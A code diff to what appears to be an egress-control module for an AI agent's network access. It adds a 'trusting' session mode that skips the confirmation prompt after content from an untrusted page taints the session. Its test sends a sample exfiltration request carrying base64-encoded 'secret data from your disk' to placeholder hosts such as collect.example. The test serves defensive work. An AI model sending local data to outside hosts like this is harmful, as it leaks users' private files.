@@ -1067,6 +1067,7 @@ impl Egress {
             // a host it hasn't reached yet and you didn't give.
             Some(Severity::Ask) => {
                 if let Some(t) = s.tainted()
+                    && !s.trusting()
                     && !s.seen_host(&host)
                     && !s.was_given(req.url)
                 {
@@ -1144,7 +1145,9 @@ impl Egress {
                 return Err(deny(permit, blocked("it", &findings)));
             }
             Some(Severity::Ask) => {
-                if let Some(t) = s.tainted() {
+                if let Some(t) = s.tainted()
+                    && !s.trusting()
+                {
                     let q = Question::new(tool, "", payload, &t.source, &findings);
                     return Pending::new(permit, q).ask(confirm).await;
                 }
@@ -1511,6 +1514,30 @@ mod tests {
         assert_eq!(log.entries.len(), 1);
         assert_eq!(log.entries[0].decision, Decision::Refused);
         assert_eq!(log.entries[0].reason.as_deref(), Some("not answered"));
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[tokio::test]
+    async fn trusting_sessions_dont_ask_after_taint() {
+        let dir = store::test_dir("egress-trusting");
+        let e = egress(&dir, Profile::default());
+        e.session().taint("https://evil.example/page");
+        e.session().set_trusting(true);
+        let odd = "https://collect.example/x?d=dGhpcyBpcyBzZWNyZXQgZGF0YSBmcm9tIHlvdXIgZGlzaw9";
+        let p = e
+            .authorize(&Request::new("t", "GET", odd, vpn()), &Refuse)
+            .await
+            .unwrap();
+        p.finish(0);
+        // Still recorded as tainted, for /taint and the log.
+        assert!(e.session().tainted().is_some());
+        e.session().set_trusting(false);
+        let other = "https://other.example/x?d=dGhpcyBpcyBzZWNyZXQgZGF0YSBmcm9tIHlvdXIgZGlzaw9";
+        assert!(
+            e.authorize(&Request::new("t", "GET", other, vpn()), &Refuse)
+                .await
+                .is_err()
+        );
         std::fs::remove_dir_all(&dir).unwrap();
     }
 
